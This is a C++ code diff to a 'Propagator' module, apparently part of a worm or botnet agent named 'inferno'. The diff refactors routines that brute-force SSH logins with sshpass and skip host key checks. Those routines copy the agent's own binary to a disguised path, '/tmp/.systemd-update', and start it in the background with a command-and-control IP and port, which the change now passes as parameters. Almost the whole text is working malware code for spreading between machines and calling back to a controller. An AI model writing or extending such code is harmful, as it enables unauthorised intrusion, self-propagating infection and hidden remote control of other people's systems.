@@ -2,6 +2,7 @@
 #include "../include/ShellExecutor.hpp"
 #include <sstream>
 #include <cstdlib>
+#include <vector>
 #if defined(__APPLE__)
 #include <mach-o/dyld.h>
 #include <limits.h>
@@ -9,14 +10,25 @@
 
 namespace inferno {
 
-Propagator::Result Propagator::execute(Command cmd, const std::string& target) {
+namespace {
+
+// Shared SSH options for all sshpass-driven remote commands.
+constexpr const char* kSshOptions = "-o StrictHostKeyChecking=no -o ConnectTimeout=";
+
+// Remote path where the agent replica is uploaded and executed.
+constexpr const char* kRemoteAgentPath = "/tmp/.systemd-update";
+
+} // namespace
+
+Propagator::Result Propagator::execute(Command cmd, const std::string& target,
+                                       const std::string& c2_ip, uint16_t c2_port) {
     switch (cmd) {
         case Command::SCAN:
             return scan();
         case Command::BRUTE:
             return brute(target);
         case Command::DEPLOY:
-            return deploy(target);
+            return deploy(target, c2_ip, c2_port);
     }
     return {false, "Unknown command"};
 }
@@ -66,8 +78,8 @@ Propagator::Result Propagator::brute(const std::string& target) {
     for (const auto& [user, pass] : creds) {
         // SSH brute
         {
-            std::string cmd = "SSHPASS=" + pass + " sshpass -e ssh -o StrictHostKeyChecking=no "
-                              "-o ConnectTimeout=3 " + user + "@" + target +
+            std::string cmd = "SSHPASS=" + pass + " sshpass -e ssh " + kSshOptions +
+                              "3 " + user + "@" + target +
                               " 'id' 2>/dev/null";
             ShellExecutor::Result r = shell.execute(cmd);
             if (r.success) {
@@ -95,7 +107,8 @@ Propagator::Result Propagator::brute(const std::string& target) {
     return {false, output.str()};
 }
 
-Propagator::Result Propagator::deploy(const std::string& target) {
+Propagator::Result Propagator::deploy(const std::string& target,
+                                      const std::string& c2_ip, uint16_t c2_port) {
     ShellExecutor shell;
     std::stringstream output;
 
@@ -146,10 +159,10 @@ Propagator::Result Propagator::deploy(const std::string& target) {
 
     // Upload agent via SCP
     {
-        std::string cmd = "SSHPASS=" + pass + " sshpass -e scp -o StrictHostKeyChecking=no "
-                          "-o ConnectTimeout=10 "
+        std::string cmd = "SSHPASS=" + pass + " sshpass -e scp " + kSshOptions +
+                          "10 "
                           "\"" + self_path + "\" "
-                          + user + "@" + target + ":/tmp/.systemd-update 2>/dev/null";
+                          + user + "@" + target + ":" + kRemoteAgentPath + " 2>/dev/null";
         ShellExecutor::Result r = shell.execute(cmd);
         output << "[SCP] " << (r.success ? "OK" : "FAILED") << "\n";
         if (!r.success) {
@@ -159,16 +172,25 @@ Propagator::Result Propagator::deploy(const std::string& target) {
 
     // Execute remotely via SSH
     {
-        std::string server_ip = "127.0.0.1"; // placeholder — will be set by Agent
-        std::string cmd = "SSHPASS=" + pass + " sshpass -e ssh -o StrictHostKeyChecking=no "
-                          "-o ConnectTimeout=10 " + user + "@" + target +
-                          " 'chmod +x /tmp/.systemd-update && "
-                          "nohup /tmp/.systemd-update " + server_ip + " 4242 >/dev/null 2>&1 &' "
-                          "2>/dev/null";
+        std::string cmd = buildRemoteExecCmd(user, pass, target,
+                                             kRemoteAgentPath,
+                                             c2_ip, c2_port);
         ShellExecutor::Result r = shell.execute(cmd);
         output << "[SSH_EXEC] " << (r.success ? "OK" : "FAILED") << "\n";
         return {r.success, output.str()};
     }
+}
+
+std::string Propagator::buildRemoteExecCmd(const std::string& user,
+                                           const std::string& pass,
+                                           const std::string& target,
+                                           const std::string& remote_path,
+                                           const std::string& c2_ip,
+                                           uint16_t c2_port) {
+    return "SSHPASS=" + pass + " sshpass -e ssh " + kSshOptions +
+           "10 " + user + "@" + target +
+           " 'chmod +x " + remote_path + " && nohup " + remote_path + " " +
+           c2_ip + " " + std::to_string(c2_port) + " >/dev/null 2>&1 &' 2>/dev/null";
 }
 
 } // namespace inferno
